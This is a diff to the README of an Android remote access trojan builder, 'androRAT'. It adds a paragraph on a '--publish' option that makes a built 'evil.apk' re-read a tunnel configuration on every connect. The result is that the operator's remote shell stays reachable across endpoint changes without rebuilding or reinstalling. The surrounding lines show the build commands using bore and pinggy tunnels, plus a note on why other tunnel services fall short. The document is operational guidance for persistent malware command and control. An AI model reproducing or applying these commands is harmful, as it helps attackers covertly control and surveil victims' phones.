@@ -85,6 +85,12 @@ python androRAT.py --build --tunnel bore --tunnel-port 41235 -o evil.apk
 python androRAT.py --build --tunnel pinggy -o evil.apk
 ```
 
+**Build once, run forever:** add `--publish` and the app follows endpoint
+changes automatically (it re-reads `tunnel_config.txt` in this repo on every
+connect). First run `--build --tunnel ... --publish -o evil.apk`; later sessions
+just run `--shell --tunnel ... --publish` — no rebuild, no reinstall. See
+SETUP.md §5.4.
+
 ### Why not zrok or Cloudflare free tier?
 
 Both were evaluated; **neither can replace ngrok for a bare-socket TCP client**:
